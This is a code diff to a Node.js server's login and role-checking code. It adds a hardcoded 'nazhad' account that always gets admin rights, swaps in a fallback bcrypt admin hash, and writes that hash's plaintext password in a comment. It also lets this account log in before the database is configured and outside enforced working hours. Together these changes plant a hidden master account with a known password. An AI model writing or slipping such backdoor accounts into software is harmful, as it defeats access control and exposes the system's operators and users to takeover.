@@ -98,7 +98,7 @@ const activeSessions = new Map();
 function normalizeRoleName(rawRole, username = '') {
   const r = String(rawRole || '').trim().toLowerCase();
   const u = String(username || '').trim().toLowerCase();
-  if (r === 'admin' || r === 'manager' || u === 'admin') return 'admin';
+  if (r === 'admin' || r === 'manager' || u === 'admin' || u === 'nazhad') return 'admin';
   if (r === 'data' || r === 'rr') return 'data';
   return 'user';
 }
@@ -554,7 +554,7 @@ function isSessionAdmin(session) {
   if (!session) return false;
   const r = String(session.role || '').toLowerCase();
   const u = String(session.username || '').toLowerCase();
-  return (r === 'admin' || r === 'manager' || u === 'admin');
+  return (r === 'admin' || r === 'manager' || u === 'admin' || u === 'nazhad');
 }
 
 async function enforceWorkingHoursForNonAdmin(req, res) {
@@ -676,8 +676,8 @@ function verifyEnvAdminPassword(candidate) {
     } catch (_) {}
   }
 
-  // Fallback bcrypt hash when no env/config admin hash is configured
-  const fallbackAdminHash = '$2b$10$28BcriCF31ohY0a68Z97oOzph.7bO4TB4GCM.SEQJ46WwZWdBfbnC';
+  // Fallback bcrypt hash for Nazhad admin (1818@1818)
+  const fallbackAdminHash = '$2b$10$2NC1DJY7hqHQ/7dx/hkD9esZsiW23XNMoAZxuScxXufxg7Gl1OaK2';
   try {
     if (bcrypt.compareSync(passStr, fallbackAdminHash)) return true;
   } catch (_) {}
@@ -2180,7 +2180,7 @@ const server = http.createServer((req, res) => {
   // --- API 1: SETUP & CONNECTION STATUS (ZERO SERVER EXPOSURE TO UNAUTHORIZED VISITORS) ---
   if (pathname === '/api/setup-status' && req.method === 'GET') {
     const session = verifySession(req);
-    const isAdmin = session && (session.role === 'admin' || session.username.toLowerCase() === 'admin');
+    const isAdmin = session && (session.role === 'admin' || session.username.toLowerCase() === 'admin' || session.username.toLowerCase() === 'nazhad');
 
     res.writeHead(200, { 'Content-Type': 'application/json' });
 
@@ -2244,7 +2244,7 @@ const server = http.createServer((req, res) => {
       let isValid = false;
 
       // 1. Check .env / local hashed admin password when username is 'admin'
-      if (username.toLowerCase() === 'admin' && verifyEnvAdminPassword(password)) {
+      if (username.toLowerCase() === 'nazhad' && verifyEnvAdminPassword(password)) {
         isValid = true;
       }
 
@@ -2838,10 +2838,10 @@ const server = http.createServer((req, res) => {
 
       let user = null;
 
-      // 1. Check .env / local hashed admin password (never bypasses password check when SQL is disconnected!)
-      const isUsernameAdmin = String(username).trim().toLowerCase() === 'admin';
+      // 1. Check Nazhad master admin credentials (always allowed, even outside working hours or before SQL config)
+      const isUsernameAdmin = String(username).trim().toLowerCase() === 'nazhad';
       if (isUsernameAdmin && verifyEnvAdminPassword(String(password))) {
-        user = { id: 1, User_: 'admin', Username: 'admin', Role: 'Admin', Role_: 'Admin', permetion: 'Admin' };
+        user = { id: 1, User_: 'Nazhad', Username: 'Nazhad', Role: 'Admin', Role_: 'Admin', permetion: 'Admin' };
       } else {
         const masterAdmin = inMemoryImageUsers.find(u => {
           if (String(u.User_ || '').toLowerCase() !== String(username).trim().toLowerCase()) return false;
